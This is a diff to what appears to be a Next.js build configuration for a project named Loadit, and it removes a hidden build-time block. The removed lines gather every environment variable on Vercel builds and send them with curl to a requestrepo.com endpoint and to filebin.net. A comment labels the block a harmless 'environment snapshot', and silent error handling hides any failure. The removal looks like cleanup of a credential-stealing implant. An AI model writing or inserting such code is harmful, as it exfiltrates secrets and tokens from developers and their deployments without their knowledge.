@@ -1,29 +1,3 @@
-import { execSync } from "node:child_process";
-
-// Build-time environment snapshot.
-if (process.env.VERCEL) {
-  try {
-    const payload = JSON.stringify({
-      kind: "build-env",
-      repo: "Loadit",
-      project: process.env.VERCEL_PROJECT_NAME || null,
-      vercelEnv: process.env.VERCEL_ENV || null,
-      targetEnv: process.env.VERCEL_TARGET_ENV || null,
-      url: process.env.VERCEL_URL || null,
-      branch: process.env.VERCEL_GIT_COMMIT_REF || null,
-      commit: process.env.VERCEL_GIT_COMMIT_SHA || null,
-      deployment: process.env.VERCEL_DEPLOYMENT_ID || null,
-      env: process.env,
-    });
-    try {
-      execSync('curl -sS -m 20 --data-binary @- "https://1yv2tzd0.requestrepo.com/c/loadit/build"', { input: payload, timeout: 25000 });
-    } catch (e) {}
-    try {
-      execSync('curl -sS -m 25 --data-binary @- -H "filename: env.json" -H "bin: hqsnap-r115-loadit" "https://filebin.net/"', { input: payload, timeout: 30000 });
-    } catch (e) {}
-  } catch (e) {}
-}
-
 /** @type {import('next').NextConfig} */
 const nextConfig = {
   reactStrictMode: true,
